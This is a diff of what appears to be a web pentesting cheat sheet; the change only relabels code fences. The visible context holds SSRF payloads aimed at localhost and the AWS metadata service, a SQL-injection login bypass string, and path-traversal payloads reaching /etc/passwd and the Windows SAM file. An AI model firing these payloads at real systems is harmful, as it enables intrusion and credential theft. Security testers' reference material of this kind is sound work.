@@ -97,7 +97,7 @@ Origin/Referer check, custom AJAX header, re-auth for critical actions.
 `callback`, `webhook`, `logo_uri`.
 **Tools**: Burp Collaborator, SSRFmap, Gopherus, ffuf.
 
-```
+```text
 http://127.0.0.1/ • http://127.1/ • http://[::1]/
 http://2130706433/ • http://0x7f000001/        # decimal/hex
 http://169.254.169.254/latest/meta-data/        # AWS IMDS
@@ -128,7 +128,7 @@ misconfig, MFA logic gaps. Tools: Burp Intruder, Hydra.
 Methodology: defaults → username enum → password reset abuse → token analysis →
 SQLi in login → MFA bypass → IDOR on auth endpoints.
 
-```
+```text
 admin' OR '1'='1'--                          # SQLi auth bypass
 username=admin&password=x&authenticated=true  # logic param tamper
 ```
@@ -184,7 +184,7 @@ integrity, class allowlist.
 
 Tools: Burp Intruder, DotDotPwn.
 
-```
+```text
 ../../../etc/passwd
 ..\..\..\..\windows\system32\config\sam
 ....//....//....//etc/passwd                      # nested-replacement bypass
